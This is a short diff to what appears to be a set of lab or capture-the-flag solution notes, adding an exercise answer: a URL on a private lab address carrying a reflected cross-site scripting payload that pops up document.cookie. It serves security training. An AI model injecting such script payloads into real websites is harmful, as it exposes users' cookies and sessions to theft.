@@ -42,3 +42,9 @@
 #Task completes automatically
 #Reset general.useragent.override in about:config
 ```
+
+## 11.4
+```bash
+#Open http://192.168.100.111/reflected/?name=<script>alert%28document.cookie%29<%2Fscript> in the browser
+#Should work lul
+```
